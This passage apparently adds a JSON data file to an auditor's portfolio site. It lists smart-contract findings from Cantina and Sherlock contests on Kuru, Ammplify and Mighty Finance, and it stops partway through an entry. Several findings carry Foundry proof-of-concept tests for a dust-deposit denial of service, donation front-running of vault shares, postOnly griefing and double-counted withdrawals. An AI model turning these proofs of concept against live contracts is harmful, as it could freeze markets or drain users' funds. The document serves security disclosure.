@@ -1,0 +1,483 @@
+[
+  {
+    "slug": "kuru",
+    "platform": "Cantina",
+    "protocol": "Kuru Protocol",
+    "pill": "paper",
+    "rank": "3rd / 723 · podium",
+    "scope": "On-chain order-book exchange, margin trading engine, and multi-asset vault contracts.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/Kuru",
+    "findings": [
+      {
+        "title": "Denial of Service via Dust Liquidity Provisioning",
+        "summary": "<p>An attacker can permanently freeze the market with a single, inexpensive transaction. By being the first to deposit a tiny, \"dust-like\" amount of funds, the attacker puts the vault into a fragile state due to a mathematical rounding flaw. As a result, any subsequent, normal-sized trade gets trapped in an infinite loop, runs out of gas, and fails. This attack renders the market permanently unusable for all legitimate users.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The vulnerability is a critical Denial of Service (DoS) that stems from a mathematical flaw when the vault operates with extremely low liquidity. The core issue is that the logic for filling trades in the _matchAggressiveBuyWithCap and _fillVaultForBuy functions does not safely handle the rounding errors that occur when the vaultAskOrderSize is a tiny, dust-like number. The attack path is as follows:</p>\n<ol>\n<li>The Setup: An attacker acts as the first liquidity provider. They call the deposit function, which in turn calls _mintAndDeposit. They provide a very small, \"dust-like\" amount for baseDeposit and quoteDeposit (e.g., 0.1 ether). Inside _mintAndDeposit, the _getVaultSizesForBaseAmount function is called. Due to integer division and the contract's constants, this tiny deposit results in an absurdly small _newAskSize (e.g., 4). This fragile state is then permanently saved to the market contract via market.updateVaultOrdSz.</li>\n<li>The Trigger (The Victim's Trade): A normal user then attempts to execute a regular-sized market buy. This calls the _matchAggressiveBuyWithCap function, which begins its while loop to fill the order.</li>\n<li>The Infinite Loop: The while loop calls _fillVaultForBuy. Inside this function, the math to calculate the sizeFilled for each iteration is performed against the dust-like liquidity (4). The integer division in the formula _cachedLastVaultSize = toU96(FixedPointMathLib.mulDiv(...)) causes the size to shrink 4 -&gt; 3 -&gt; 2 -&gt; 1 -&gt; 0. Once the _availableSize becomes 0, the line sizeLeft -= _availableSize becomes sizeLeft -= 0. The sizeLeft variable stops decreasing, but the loop's exit condition (sizeLeft &gt; 0) is still true. The transaction is now trapped in an infinite loop.</li>\n</ol>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Add a Minimum deposit check for the first LP</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": "    function test_DOS_via_DustLiquidity() public {\n        address attacker = genAddress();\n        uint256 tinyBaseDeposit = 0.1 ether;\n        uint256 tinyQuoteDeposit = 0.1 ether;\n        eth.mint(attacker, tinyBaseDeposit);\n        usdc.mint(attacker, tinyQuoteDeposit);\n        vm.startPrank(attacker);\n        eth.approve(address(vault), tinyBaseDeposit);\n        usdc.approve(address(vault), tinyQuoteDeposit);\n        vault.deposit(tinyBaseDeposit, tinyQuoteDeposit, attacker);\n        vm.stopPrank();\n        (,,,,,, uint96 vaultAskSize,) = orderBook.getVaultParams();\n        console.log(\"Vault size created by dust deposit:\", vaultAskSize);\n        assertTrue(vaultAskSize > 0, \"Dust deposit failed to create any liquidity size\");\n        console.log(\" A victim attempts a large trade \");\n\n        address victim = genAddress();\n        uint256 victimQuoteAmount = 50_000 * 1e18; // A large trade\n        \n        usdc.mint(victim, victimQuoteAmount);\n        vm.startPrank(victim);\n        usdc.approve(address(marginAccount), victimQuoteAmount);\n        marginAccount.deposit(victim, address(usdc), victimQuoteAmount);\n        console.log(\"Expecting the transaction to panic from an infinite loop\");\n        vm.expectRevert(); \n        // This transaction will get stuck in an infinite loop inside `_matchAggressiveBuyWithCap`\n        // because the `sizeFilled` in each iteration will round down to zero.\n        orderBook.placeAndExecuteMarketBuy(\n            uint96((victimQuoteAmount * PRICE_PRECISION) / 1e18),\n            0, \n            true, // Use the margin account\n            false // Not FillOrKill, to ensure it doesn't revert for that reason\n        );\n        console.log(\"SUCCESS: The transaction failed as expected, Ez...\");\n    }\n"
+          }
+        ]
+      },
+      {
+        "title": "Asset Inflation via Untracked Deposits",
+        "summary": "<p>In the vault's deposit and minting logic that allows an attacker to manipulate the share price calculation by making a direct, untracked deposit (a \"donation\") to the vault's account. This manipulation forces subsequent liquidity providers to overpay for their shares, leading to a direct financial loss for the victim and a corresponding gain for the attacker.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The vulnerability stems from the vault's reliance on an external, manipulable balance as its source of truth for total assets. The _convertToAssets function, which is called during a deposit or mint, calculates the value of shares based on the vault's totalAssets(). The totalAssets() function, in turn, reads the vault's raw token balance directly from the MarginAccount contract.\nThis breaks the security guarantee that the vault's internal accounting should be isolated from external influence. The MarginAccount.deposit function allows any user to directly transfer tokens to the vault's address, bypassing the vault's own controlled deposit function. Describe which security guarantees it breaks and how it breaks them. If this bug does not automatically happen, showcase how a malicious input would propagate through the system to the part of the code where the issue occurs.\nA malicious user can exploit this by front-running a legitimate liquidity provider's transaction:</p>\n<ul>\n<li>The attacker sees a large, legitimate deposit transaction from a victim (Bob) in the mempool.</li>\n<li>The attacker front-runs Bob by calling MarginAccount.deposit directly, sending an untracked, unbalanced amount of tokens to the vault's address.</li>\n<li>Bob's deposit transaction now executes. The internal share calculation reads the now-inflated and imbalanced totalAssets() from the MarginAccount.</li>\n<li>The flawed calculation forces Bob to deposit more assets than he should have for the number of shares he receives, causing him an immediate financial loss.</li>\n</ul>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Add a state variable and track the main balance using it and mint shares according to it.</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": "        function test_MempoolFrontRunAttack_MintFunction() public {\n    console.log(\"=== MEMPOOL FRONT-RUN ATTACK: Mint Function ===\");\n\n    // Step 1: Create initial liquidity pool (Alice)\n    uint256 aliceBaseDeposit = 1000 ether;\n    uint256 aliceQuoteDeposit = 1000 ether;\n\n    address alice = genAddress();\n    eth.mint(alice, aliceBaseDeposit);\n    usdc.mint(alice, aliceQuoteDeposit);\n\n    vm.startPrank(alice);\n    eth.approve(address(vault), aliceBaseDeposit);\n    usdc.approve(address(vault), aliceQuoteDeposit);\n    uint256 aliceShares = vault.deposit(aliceBaseDeposit, aliceQuoteDeposit, alice);\n    vm.stopPrank();\n\n    console.log(\"Alice shares:\");\n    console.log(aliceShares);\n\n    // Step 2: Bob wants to mint shares\n    uint256 bobSharesToMint = 100; // Some number of shares\n    address bob = genAddress();\n\n    // Preview what Bob should get before manipulation\n    (uint256 expectedBase, uint256 expectedQuote) = vault.previewMint(bobSharesToMint);\n    console.log(\"Expected base/quote for mint BEFORE attack:\");\n    console.log(expectedBase);\n    console.log(expectedQuote);\n\n    // Reserves before attack\n    (uint256 vb0, uint256 vq0) = vault.totalAssets();\n    console.log(\"Reserves BEFORE attack (base, quote):\");\n    console.log(vb0);\n    console.log(vq0);\n\n    // Step 3: ATTACK - Front-run by inflating vault's quote balance\n    uint256 addQuote = vq0 / 10; // 10% of current reserves\n    address attacker = genAddress();\n    usdc.mint(attacker, addQuote);\n\n    vm.startPrank(attacker);\n    usdc.approve(address(marginAccount), addQuote);\n    marginAccount.deposit(address(vault), address(usdc), addQuote);\n    vm.stopPrank();\n\n    // Reserves after attack\n    (uint256 vb1, uint256 vq1) = vault.totalAssets();\n    console.log(\"Reserves AFTER attack (base, quote):\");\n    console.log(vb1);\n    console.log(vq1);\n\n    // Step 4: Bob's mint() call now reads manipulated reserves\n    vm.startPrank(bob);\n    // Bob needs to have enough tokens to actually mint\n    eth.mint(bob, expectedBase * 2); // Give extra to be safe\n    usdc.mint(bob, expectedQuote * 2);\n    eth.approve(address(vault), expectedBase * 2);\n    usdc.approve(address(vault), expectedQuote * 2);\n\n    // This will call _convertToAssets(isDeposit=true) with manipulated reserves\n    (uint256 actualBase, uint256 actualQuote) = vault.mint(bobSharesToMint, bob);\n    vm.stopPrank();\n\n    console.log(\"Actual base/quote received for mint AFTER attack:\");\n    console.log(actualBase);\n    console.log(actualQuote);\n\n    // Step 5: Impact analysis\n    if (actualBase != expectedBase || actualQuote != expectedQuote) {\n        console.log(\"MANIPULATION DETECTED!\");\n        console.log(\"Base difference:\");\n        console.log(int256(actualBase) - int256(expectedBase));\n        console.log(\"Quote difference:\");\n        console.log(int256(actualQuote) - int256(expectedQuote));\n    } else {\n        console.log(\"No manipulation detected in this test\");\n    }\n\n    // Assertions\n    assertEq(vb1, vb0, \"Base reserve should not change for quote-only attack\");\n    assertGt(vq1, vq0, \"Quote reserve should increase\");\n    \n    // The key assertion: mint() should be affected by the manipulation\n    assertTrue(\n        actualBase != expectedBase || actualQuote != expectedQuote,\n        \"Mint function should be affected by reserve manipulation\"\n    );\n}\n"
+          }
+        ]
+      },
+      {
+        "title": "Flawed postOnly Logic Allows Griefing",
+        "summary": "<p>The postOnly parameter in the addBuyOrder and addSellOrder functions is checked after the aggressive matching logic has already executed. This breaks the core promise of a postOnly order, which should fail before any trade occurs. This flaw can be exploited by an attacker to \"grief\" market makers by front-running their orders and forcing them to revert, causing a loss of gas fees.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The addBuyOrder and addSellOrder functions. A postOnly order is designed to guarantee that the user will be a passive \"maker\" and will never execute as an aggressive \"taker.\" The contract should reject a postOnly order if it would match against an existing order.</p>\n<p>The current implementation gets the order of operations wrong:</p>\n<ol>\n<li>A user submits an order with _postOnly = true.</li>\n<li>The contract first calls _matchAggressiveBuyWithCap or _matchAggressiveSell. This function's entire purpose is to aggressively fill the order against the best available prices. If a match exists, a trade happens here.</li>\n<li>Only after the trade has already been executed does the code check the _postOnly flag with the line: require(_remainingSize == _size, OrderBookErrors.PostOnlyError()); If a trade occurred, this check will correctly fail, and the transaction will revert.</li>\n</ol>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>The fix is to move the _postOnly check to the beginning of the addSellOrder and addBuyOrder functions, before any funds are consumed or any matching logic is executed.</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": "    function test_PostOnlyGriefingAttack() public {        \n        address normalUser = genAddress();\n        uint32 initialBidPrice = 200 * PRICE_PRECISION; // e.g., $200.00\n        uint96 initialBidSize = 10 * SIZE_PRECISION;\n        // Fund the user and have them place a buy order\n        _addBuyOrder(normalUser, initialBidPrice, initialBidSize, 0, true); // The user's order is postOnly\n        // Sanity check the market state\n        (uint256 bestBid, ) = orderBook.bestBidAsk();\n        uint256 expectedBestBid = uint256(initialBidPrice) * vaultPricePrecision / PRICE_PRECISION;\n        assertEq(bestBid, expectedBestBid, \"Initial best bid was not set correctly\");\n        console.log(\"Initial best bid is set at:\", bestBid);\n        console.log(\" A market maker (Alice) submits a postOnly order\");\n        address alice = genAddress();\n        // Alice wants to sell at a price slightly higher than the current best bid.\n        // Her order should NOT trade.\n        uint32 aliceSellPrice = initialBidPrice + _tickSize; \n        uint96 aliceSellSize = 5 * SIZE_PRECISION;\n        console.log(\"An attacker front-runs Alice\");\n        address attacker = genAddress();\n        // The attacker places a small buy order at Alice's exact price.\n        // This moves the bestBid up to match Alice's sell price.\n        _addBuyOrder(attacker, aliceSellPrice, 1 * SIZE_PRECISION, 0, false);\n        // Sanity check: the price has now moved\n        (bestBid, ) = orderBook.bestBidAsk();\n        expectedBestBid = uint256(aliceSellPrice) * vaultPricePrecision / PRICE_PRECISION;\n        assertEq(bestBid, expectedBestBid, \"Attacker failed to move the best bid price\");\n        console.log(\"Attacker successfully moved the best bid to:\", bestBid);\n        // This will trigger the buggy, late `postOnly` check and cause a revert.\n        vm.startPrank(alice);\n        uint256 aliceBaseAmount = (uint256(aliceSellSize) * 10 ** eth.decimals()) / SIZE_PRECISION;\n        eth.mint(alice, aliceBaseAmount);\n        eth.approve(address(marginAccount), aliceBaseAmount);\n        marginAccount.deposit(alice, address(eth), aliceBaseAmount);\n        vm.expectRevert(OrderBookErrors.PostOnlyError.selector);\n        orderBook.addSellOrder(aliceSellPrice, aliceSellSize, true); // true for postOnly\n        console.log(\"Alice's transaction failed as expected EZZZZZZZ.....\");\n    }\n    \n"
+          }
+        ]
+      },
+      {
+        "title": "Double counting in _convertToAssetsWithNewSize",
+        "summary": "<p>In the _convertToAssetsWithNewSize function, which incorrectly calculates withdrawal amounts when a partially filled order is present. The flaw causes a \"double-counting\" of the vault's debts or credits, leading to unfair payouts and creating a vector for draining funds from the pool.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The function is responsible for calculating the assets owed to a liquidity provider upon withdrawal. It contains two main logical paths: a simple path for normal withdrawals and a complex path for when a withdrawal interacts with a partially filled order. The vulnerability lies within this complex path.\nThe code attempts to create a \"clean\" reserve state by adjusting for any outstanding debts or credits from partial fills. It then correctly calculates the user's proportional share of this clean reserve. However, it proceeds to incorrectly add or subtract the full debt/credit a second time from the user's final payout.\nA malicious user can trigger this bug by creating a specific state of partial fills before withdrawing their own liquidity. For example, by executing a trade larger than the vault's current trading size, they create a debt owed by the vault. When they subsequently withdraw, the flawed logic is triggered:</p>\n<ul>\n<li>The vault's reserve is correctly adjusted to a \"clean\" state, accounting for the debt.</li>\n<li>The flaw is triggered when the code then adds the full amount of the vault's debt to the user's already-calculated fair share, effectively paying them twice for the same liability.</li>\n<li>The user's fair share is calculated based on this clean reserve.</li>\n</ul>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "proof of concept",
+            "lang": "solidity",
+            "code": " function testDoubleSpendingOnWithdraw() public {\n    // 1) Setup: vault maker deposits balanced liquidity\n        address vaultMaker = genAddress();\n        uint256 amountBase = 1_000e18;\n        uint256 amountQuote = 2_000e18;\n\n        eth.mint(vaultMaker, amountBase);\n        usdc.mint(vaultMaker, amountQuote);\n\n        vm.startPrank(vaultMaker);\n        eth.approve(address(vault), amountBase);\n        usdc.approve(address(vault), amountQuote);\n        uint256 shares = vault.deposit(amountBase, amountQuote, vaultMaker);\n        vm.stopPrank();\n\n        // 2) Create partial fills on both sides so that partiallyFilled{Ask,Bid} > 0\n        //    - Market buy against vault ask (leave partiallyFilledAskSize > 0)\n        //    - Market sell against vault bid (leave partiallyFilledBidSize > 0)\n        (,,, uint256 vaultBestAsk, uint96 askPartially,,,) = orderBook.getVaultParams();\n        (, uint256 vaultBestBid,, , uint96 bidPartially, uint96 vaultBidOrderSize,,) = orderBook.getVaultParams();\n        // Sanity: initially partials should be 0\n        assertEq(askPartially, 0);\n        assertEq(bidPartially, 0);\n\n        // Execute a market buy to generate ask partials\n        address taker1 = genAddress();\n        uint256 quoteToBuyTokens = 500e18; // pick a mid value, enough to leave partials\n        usdc.mint(taker1, quoteToBuyTokens);\n        vm.startPrank(taker1);\n        usdc.approve(address(orderBook), quoteToBuyTokens);\n        // placeAndExecuteMarketBuy expects _quoteSize in PRICE_PRECISION units\n        orderBook.placeAndExecuteMarketBuy(\n            uint96((quoteToBuyTokens * PRICE_PRECISION) / 10 ** usdc.decimals()), 0, false, true\n        );\n        vm.stopPrank();\n\n        address taker2 = genAddress();\n        uint96 sizeToSell = 25_000_000_000;\n        uint256 baseToSellTokens = uint256(sizeToSell) * 10 ** eth.decimals() / SIZE_PRECISION;\n        eth.mint(taker2, baseToSellTokens);\n        vm.startPrank(taker2);\n        eth.approve(address(marginAccount), baseToSellTokens);\n        marginAccount.deposit(taker2, address(eth), baseToSellTokens);\n        orderBook.placeAndExecuteMarketSell(sizeToSell, 0, true, true);\n        vm.stopPrank();\n\n        (,, uint96 partiallyFilledBid,, uint96 partiallyFilledAsk,,,) = orderBook.getVaultParams();\n        assert(partiallyFilledBid > 0 || partiallyFilledAsk > 0);\n\n        // 3) Compute “fair” expected payout for a small withdraw, then compare to actual\n        uint256 ts = vault.totalSupply();\n        uint256 sharesToBurn = shares / 10; // withdraw 10% of shares\n        assertGt(sharesToBurn, 0);\n\n        // Current reserves\n        uint256 reserveBase = marginAccount.getBalance(address(vault), address(eth));\n        uint256 reserveQuote = marginAccount.getBalance(address(vault), address(usdc));\n\n        // Pro-rata (rounding down, to mirror contract mulDiv)\n        uint256 baseProRata = (sharesToBurn * reserveBase) / ts;\n        uint256 quoteProRata = (sharesToBurn * reserveQuote) / ts;\n\n         (,,, vaultBestAsk, partiallyFilledAsk,,,) = orderBook.getVaultParams();\n        (, vaultBestBid, partiallyFilledBid,, ,,,) = orderBook.getVaultParams();\n\n        // Market params (decimals/precision) from vault\n        (uint32 pricePrecision, uint96 sizePrecision,,,,,,,,,) = orderBook.getMarketParams();\n\n        // Net “owed to vault” (copying contract math/signs)\n        // base: ((ask - bid) * 10^baseDecimals) / sizePrecision\n        // quote: ((bid*price_up - ask*price_dn) * 10^quoteDecimals) / vaultPricePrecision\n        // Use int math to keep sign\n        int256 baseOwedToVault = (int256(uint256(partiallyFilledAsk)) - int256(uint256(partiallyFilledBid)))\n            * int256(int(10 ** eth.decimals())) / int256(uint256(sizePrecision));\n\n        int256 bidFunds = int256(\n            FixedPointMathLib.mulDivUp(partiallyFilledBid, vaultBestBid, sizePrecision)\n        );\n        int256 askFunds = int256(\n            FixedPointMathLib.mulDiv(partiallyFilledAsk, vaultBestAsk, sizePrecision)\n        );\n        int256 quoteOwedToVault = (bidFunds - askFunds) * int256(int(10 ** usdc.decimals())) / int256(vaultPricePrecision);\n\n        // Proportional “fair” user adjustment = (-owedToVault) * (shares/ts)\n        int256 baseDebtToUsers = -baseOwedToVault;\n        int256 quoteDebtToUsers = -quoteOwedToVault;\n        int256 baseAdj = (baseDebtToUsers * int256(sharesToBurn)) / int256(ts);\n        int256 quoteAdj = (quoteDebtToUsers * int256(sharesToBurn)) / int256(ts);\n\n        uint256 expectedBaseFair = baseProRata;\n        if (baseAdj >= 0) expectedBaseFair += uint256(baseAdj);\n        else {\n            uint256 ded = uint256(-baseAdj);\n            expectedBaseFair = expectedBaseFair > ded ? expectedBaseFair - ded : 0;\n        }\n\n        uint256 expectedQuoteFair = quoteProRata;\n        if (quoteAdj >= 0) expectedQuoteFair += uint256(quoteAdj);\n        else {\n            uint256 qded = uint256(-quoteAdj);\n            expectedQuoteFair = expectedQuoteFair > qded ? expectedQuoteFair - qded : 0;\n        }\n\n        // 4) Withdraw and measure received amounts\n        uint256 baseBefore = eth.balanceOf(vaultMaker);\n        uint256 quoteBefore = usdc.balanceOf(vaultMaker);\n\n        vm.startPrank(vaultMaker);\n        vault.withdraw(sharesToBurn, vaultMaker, vaultMaker);\n        vm.stopPrank();\n\n        uint256 baseAfter = eth.balanceOf(vaultMaker);\n        uint256 quoteAfter = usdc.balanceOf(vaultMaker);\n\n        uint256 baseReceived = baseAfter - baseBefore;\n        uint256 quoteReceived = quoteAfter - quoteBefore;\n\n        console.log(\"-------------------------\");\n        console.log(\"Base received::\", baseReceived);\n        console.log(\"Base fair expected::::\", expectedBaseFair);\n        console.log(\"---------------------------\");\n        console.log(\"Quote receives::\", quoteReceived);\n        console.log(\"expected fair quote::\", expectedQuoteFair);\n\n        assertGt(baseReceived, expectedBaseFair, \"base: no!!! double-credit observed\");\n        assertGt(quoteReceived, expectedQuoteFair, \"quote: no!!! double-credit observed\");\n    }\n"
+          },
+          {
+            "label": "suggested fix",
+            "lang": "solidity",
+            "code": "            if (_baseOwedToVault < 0) {\n                _reserveBase = _reserveBase - (uint256(-1 * _baseOwedToVault));\n                _baseOwedToUser =\n                    FixedPointMathLib.mulDiv(\n                        shares,\n                        _reserveBase,\n                        totalSupply()\n                    ) +\n                    // @audit wwhat is this?\n                    uint256(-1 * _baseOwedToVault);\n            } else {\n                _reserveBase = _reserveBase + (uint256(_baseOwedToVault));\n                _baseOwedToUser =\n                    FixedPointMathLib.mulDiv(\n                        shares,\n                        _reserveBase,\n                        totalSupply()\n                    )-\n                    // @audit what is this double spending?\n                    uint256(_baseOwedToVault);\n            }\n            if (_quoteOwedToVault < 0) {\n                _reserveQuote =\n                    _reserveQuote -\n                    (uint256(-1 * _quoteOwedToVault));\n                _quoteOwedToUser =\n                    FixedPointMathLib.mulDiv(\n                        shares,\n                        _reserveQuote,\n                        totalSupply()\n                    ) +\n                    //@audit overspending?\n                    uint256(-1 * _quoteOwedToVault);\n            } else {\n                _reserveQuote = _reserveQuote + (uint256(_quoteOwedToVault));\n                _quoteOwedToUser =\n                    FixedPointMathLib.mulDiv(\n                        shares,\n                        _reserveQuote,\n                        totalSupply()\n                    ) -\n                    // //@audit overspending?\n                    uint256(_quoteOwedToVault);\n            }\n"
+          }
+        ]
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "ammplify",
+    "platform": "Sherlock",
+    "protocol": "Ammplify",
+    "pill": "essay",
+    "rank": "19th place",
+    "scope": "Uniswap v4 custom liquidity amplification hook and dynamic rebalancing logic.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/Ammplify",
+    "findings": [
+      {
+        "title": "Incorrect State updating in adjust Maker leads stale liquidity value",
+        "summary": "",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The protocol fee calculation mechanism relies on the value of the aaset.liq to determine user share of the accrued fee. however after a liquidity adjustment via adjustMaker(), the asset.liq storage variable is not updated to reflect the new liquidity, which result in all subsequent fee calculations using the outdated liquidity value leading to incorrect fee payout and accounting issues. In the adjustMaker(), the asst.liq is not updated with the new value, and user liquidity is passed into this struct and used throughout the tree walk to calculate the user shares of fees. This situation can lead to both over and underpayment.\nhttps://github.com/sherlock-audit/2025-09-ammplify/blob/main/Ammplify/src/facets/Maker.sol#L55-L97</p>"
+          },
+          {
+            "label": "impact",
+            "html": "<p>Under and over payment of the fees to the user.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Update the asset.liq with the new adjusted liquidity.</p>"
+          }
+        ],
+        "codes": []
+      }
+    ],
+    "private": false
+  },
+  {
+    "slug": "mighty",
+    "platform": "Cantina",
+    "protocol": "Mighty Finance",
+    "pill": "paper",
+    "rank": "117th / 629",
+    "scope": "Leveraged yield farming, multi-token collateral debt positions, and cross-margin lending on Sonic.",
+    "writeup_url": "https://github.com/Ritik-Agarwal50/security-portfolio/tree/main/Mighty_Finance",
+    "findings": [
+      {
+        "title": "Slippage Issue in openPosition Function Due to Missing Minimum Amounts",
+        "summary": "<p>The <code>openPosition</code> function is vulnerable to MEV attacks and slippage issues due to the absence of minimum slippage tolerance (<code>amount0Min</code> and <code>amount1Min</code> are set to 0). This flaw allows attackers to manipulate the price during transaction processing, leading to potential user loss by executing arbitrage or front-running attacks.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The <code>openPosition</code> function, when interacting with the position manager to mint liquidity position, sets both <code>amount0Min</code> and <code>amount1Min</code> to 0:  </p>\n<ul>\n<li><a href=\"https://cantina.xyz/code/616d8bb4-16ce-4ca9-9ce9-5b99d6e146ef/contracts/shadow/ShadowRangePositionImpl.sol?lines=122,123\">ShadowRangePositionImpl.sol: line 122-123</a></li>\n</ul>\n<p>This causes the slippage issue. Without setting a minimum limit, an attacker can front-run the transaction and try to manipulate the price, leading to the victim accepting worse rates than expected.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>To mitigate this issue, add slippage protection on amount0min and amount1min. mitigate</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "code snippet",
+            "lang": "solidity",
+            "code": "amount0Min: 0,\namount1Min: 0"
+          }
+        ]
+      },
+      {
+        "title": "Lack of Validation Leading to Ping-Pong Situation and Imbalanced Position Creation",
+        "summary": "<p>The lack of proper validation in the <code>ShadowRangeVault::openPosition()</code> function causes an imbalance when creating a position. Without validating the desired token amounts, mismatched values are passed to the <code>ShadowRangePositionImpl::openPosition()</code>. This leads to incorrect swaps being executed in an attempt to match the desired token amounts. As a result, the system creates positions with incorrect token quantities, which also causes errors during token minting and results in erroneous emitted data.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>Code of \n<a href=\"https://cantina.xyz/code/616d8bb4-16ce-4ca9-9ce9-5b99d6e146ef/contracts/shadow/ShadowRangeVault.sol?lines=152,240\">ShadowRangeVault::openPosition</a></p>\n<p>The issue begins in the <code>ShadowRangeVault::openPosition()</code> function, where users pass parameters, including <code>amount0Desired</code> and <code>amount1Desired</code>, representing the desired token amounts. These values can be different from the principal amounts (<code>amount0Principal</code> and <code>amount1Principal</code>). However, the function lacks any validation to ensure that the desired amounts match the principal amounts or that the sum of the principal and borrowed amounts aligns with the desired amounts. Without this check, an imbalance occurs in the position creation process.</p>\n<ul>\n<li><a href=\"https://cantina.xyz/code/616d8bb4-16ce-4ca9-9ce9-5b99d6e146ef/contracts/shadow/ShadowRangePositionImpl.sol?lines=88,106\">Swaping Code</a></li>\n</ul>\n<p>As the function progresses, state variables are set, and the amounts are transferred to the <code>ShadowRangePositionImpl</code> contract, which handles the core logic. When calling <code>ShadowRangePositionImpl::openPosition()</code> with the desired amounts and other parameters, the function checks the balance of <code>token0</code>. If the balance is insufficient to meet <code>amount0Desired</code>, the contract swaps <code>token1</code> for <code>token0</code> to match the desired amount, and similarly for <code>token1</code>.</p>\n<p>However, a problematic scenario arises when the attacker provides a larger <code>amount0Desired</code> than the principal amount, which leads to a swap where <code>token0</code> is exchanged for <code>token1</code>. This swap decreases the <code>token1</code> balance, prompting the contract to swap <code>token0</code> back to <code>token1</code>, creating a ping-pong situation. Eventually, <code>token0</code>ends up with a lower balance than desired, while token1 matches its desired amount.</p>\n<p>Despite this imbalance, the contract proceeds with approval and minting. Ideally, the minting process should revert because the desired amounts don't align. However, since both <code>amount0Min</code> and <code>amount1Min</code> are set to 0, the minting process doesn't revert and instead mints an incorrect amount of tokens. This results in an imbalanced position being created with incorrect data, which is then emitted as incorrect state information.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Add checks to ensure that the amount0Desired and amount1Desired match the principal amounts or the sum of principal and borrowed amounts. If there is any mismatch, revert the transaction to prevent creating imbalanced positions.\nModify the minting process to include proper slippage constraints. Currently, <code>amount0Min</code> and <code>amount1Min</code> are set to 0, allowing any amount to be minted. Set these values to a reasonable minimum threshold to prevent slippage and mitigate potential attacks.</p>"
+          }
+        ],
+        "codes": []
+      },
+      {
+        "title": "Unwrapping excessinve WETH in unwrapWETH9() function",
+        "summary": "<p>The unwrapWETH9 function unwraps the entire WETH balance of the contract and sends it to the user.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The function:\n<code>function unwrapWETH9(uint256 amountMinimum, address recipient) internal</code> The intention of this amountMinimum parameter suggests that the contract should unwrap at least that much WETH to ETH and send it to the recipient. However, the implementation unwraps the full WETH balance of the contract. https://cantina.xyz/code/616d8bb4-16ce-4ca9-9ce9-5b99d6e146ef/contracts/PaymentsUpgradeable.sol?lines=27,32</p>\n<p>This creates the issue:</p>\n<ul>\n<li>All WETH is unwrapped, not only the requested amount.</li>\n<li>May interfere with accounting logic, pool logic, or upcoming transactions that expect remaining balances.\nDescribe which security guarantees it breaks and how it breaks them. If this bug does not automatically happen, showcase how a malicious input would propagate through the system to the part of the code where the issue occurs.</li>\n</ul>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>-&gt; Unwrap and send only the required amount</p>\n<p>This will ensure that only the required ETH amount is unwrapped and sent.</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "code snippet",
+            "lang": "solidity",
+            "code": "uint256 balanceWETH9 = IWETH9(WETH9).balanceOf(address(this));\nrequire(balanceWETH9 >= amountMinimum, Errors.VL_INSUFFICIENT_WETH9);\nif (balanceWETH9 > 0) {\n    IWETH9(WETH9).withdraw(balanceWETH9);\n    TransferHelper.safeTransferETH(recipient, balanceWETH9);\n}"
+          },
+          {
+            "label": "suggested fix",
+            "lang": "solidity",
+            "code": "function unwrapWETH9(uint256 amountMinimum, address recipient) internal {\n    uint256 balanceWETH9 = IWETH9(WETH9).balanceOf(address(this));\n    require(balanceWETH9 >= amountMinimum, Errors.VL_INSUFFICIENT_WETH9);\n\n    IWETH9(WETH9).withdraw(amountMinimum);\n    TransferHelper.safeTransferETH(recipient, amountMinimum);\n}"
+          }
+        ]
+      },
+      {
+        "title": "fee-on-transfer token create incorrect accounting in stake function also revert tx of last user",
+        "summary": "<p>The StakingRewards::stake() function assumes that the full amount is passed and transferred, but a fee-on-transfer token results in less being received than expected, leading to reward miss calculation and potential fund loss.</p>",
+        "sections": [
+          {
+            "label": "",
+            "html": "<p>The StakingRewards::stake() function records the amount passed by the user without validatingthe actual amount of tokens received by the contract. For tokens with a fee-on-transfer mechanism, the amount send form the user is greater than the amount contract actually received. THis causes a mismatch in accounting.</p>\n<ul>\n<li><a href=\"https://cantina.xyz/code/616d8bb4-16ce-4ca9-9ce9-5b99d6e146ef/contracts/lendingpool/StakingRewards.sol?lines=146,147\">StakingRewards.sol lines: 146,147</a></li>\n</ul>\n<p>If the user send 100 tokens and 5 are burned due to transfer fee, the contract only receives 95 tokens however, <code>balanceOf[onBehalfOf]</code> and <code>totalStaked</code> are both increase by <code>100</code> not <code>95</code> leading to accounting issue. This will be problematic on <code>unstake</code> as the last user to call it will get their transaction reverted because of insufficient balance in the contract.</p>"
+          },
+          {
+            "label": "fix",
+            "html": "<p>Check the balance before and after the deposit(stake) and use the difference between the two as the actual transferred value.</p>"
+          }
+        ],
+        "codes": [
+          {
+            "label": "code snippet",
+            "lang": "solidity",
+            "code": "function stake(uint256 amount, address onBehalfOf) external nonReentrant updateReward(onBehalfOf) {\n        require(amount > 0, \"amount = 0\");\n\n        stakedToken.safeTransferFrom(msg.sender, address(this), amount);\n\n        balanceOf[onBehalfOf] += amount;\n        totalStaked += amount;\n\n        emit Staked(msg.sender, onBehalfOf, amount);\n    }"
+          }
+        ]
+      },
+      {
+        "title": "ShadwoRangeVault::openPosition() Allows Creation of Dead Positions with Zero Liquidity",
